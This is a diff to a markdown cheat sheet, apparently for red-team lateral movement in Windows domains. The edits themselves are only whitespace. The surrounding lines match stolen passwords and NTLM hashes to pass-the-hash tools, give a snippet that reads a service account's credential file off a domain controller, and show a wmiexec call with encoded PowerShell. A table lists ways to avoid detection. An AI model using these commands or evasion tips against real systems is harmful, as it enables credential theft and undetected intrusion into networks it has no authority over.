@@ -5,7 +5,7 @@
 ## Quick selection matrix
 
 | Have | Target OS | SMB signing | Best method | Tool |
-|------|-----------|-------------|-------------|------|
+| ------ | ----------- | ------------- | ------------- | ------ |
 | Plaintext | Windows | any | WinRM or SMB | evil-winrm, impacket-wmiexec |
 | NTLM hash | Windows | disabled | Pass-the-hash SMB | impacket-wmiexec -hashes |
 | NTLM hash | Windows | enabled | Pass-the-hash WinRM | evil-winrm -H |
@@ -74,6 +74,7 @@ c = Client("dc01.corp.local", auth="kerberos", negotiate_service="HTTP",
            ssl=True, cert_validation=False)
 out, streams, had_err = c.execute_ps("whoami; hostname; type C:\\Users\\svc_bkp\\Documents\\creds.xml")
 ```
+
 Wrap the whole call in `faketime '+Xh'` if the DC clock skews (see `kerberos-only-and-badsuccessor.md` clock-skew matrix).
 
 ---
@@ -122,7 +123,7 @@ impacket-wmiexec domain/user:pass@<target> "powershell -enc <b64_cmd>"
 ## Detection signatures to avoid
 
 | Method | Detection source | Avoid by |
-|--------|-----------------|----------|
+| -------- | ----------------- | ---------- |
 | PSExec | Service creation + ADMIN$ write | Use WMIExec instead |
 | WMIExec | WMI event 4688 + unusual parent | Time writes to low-traffic hours |
 | Rubeus in memory | LSASS access, unusual process | Use Rubeus from trusted parent |
